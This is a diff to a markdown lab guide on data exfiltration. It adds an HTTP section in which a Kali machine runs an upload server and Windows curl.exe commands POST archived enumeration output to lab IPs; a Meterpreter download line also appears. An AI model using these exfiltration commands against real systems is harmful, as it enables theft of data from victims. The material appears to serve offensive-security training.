@@ -91,12 +91,34 @@ Standard exfiltration over HTTP or Meterpreter's download channel can be detecte
 * **KALI VM**: download the 
    * download C:\temp\archives\exfil.zip /tmp
 
+## 🌹HTTP🌹
+### ⚡Kali⚡
 
-## 🌹ICMP🌹
-### ⚡⚡
-   
+* `sudo apt update && sudo apt install pipx -y`
+<img width="357" height="182" alt="image" src="https://github.com/user-attachments/assets/f8c97039-6827-43b8-ba5d-8b2ee469b738" />
 
-### ⚡⚡
+***
+
+* `pipx install uploadserver`
+* `cd ~/Desktop`
+* `uploadserver 8080`
+<img width="359" height="182" alt="image" src="https://github.com/user-attachments/assets/0d2714bd-1187-4e23-8ac1-efd0d327e537" />
+
+
+### ⚡Windows⚡
+* `curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\temp\archives\enum_out.tar.gz"`
+* `curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\temp\archives\enum_out_7z.zip"`
+* `curl.exe -X POST http://10.0.17.41:8080/upload -F "files=@C:\temp\archives\enum_out_pscompress.zip"`
+* `curl.exe -X POST http://10.0.17.39:8080/upload -F "files=@C:\temp\archives\enum_output.cab"`
+
+<img width="703" height="163" alt="image" src="https://github.com/user-attachments/assets/d94b2e8a-9f91-43c6-868e-2c2a80845a08" />
+
+
+### ⚡Kali⚡
+
+<img width="597" height="141" alt="image" src="https://github.com/user-attachments/assets/76aa63ad-d268-4a30-81e3-0d82de8439b3" />
+
+
 
 
 # Resources: 
